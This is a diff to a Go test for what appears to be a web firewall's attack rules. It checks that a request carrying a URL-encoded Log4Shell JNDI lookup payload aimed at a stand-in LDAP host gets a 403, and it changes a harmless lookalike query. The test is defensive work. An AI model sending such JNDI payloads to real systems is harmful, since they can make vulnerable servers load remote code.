@@ -251,7 +251,7 @@ func TestAttackRulesLookAtWhatATemporaryRuleRefuses(t *testing.T) {
 		if w := do(p, "GET", "/search?q=%24%7Bjndi:ldap://x.example/a%7D", attacker, ""); w.Code != 403 {
 			t.Fatalf("%s: %d", mode, w.Code)
 		}
-		do(p, "GET", "/search?q=it+costs+%245+%7Breally%7D", "192.0.2.9", "")
+		do(p, "GET", "/search?q=it+costs+%24x+%7Breally%7D", "192.0.2.9", "")
 		p.Close()
 		attacked, honest := false, false
 		segs, _ := events.Finished(p.cfg.DataDir + "/events")
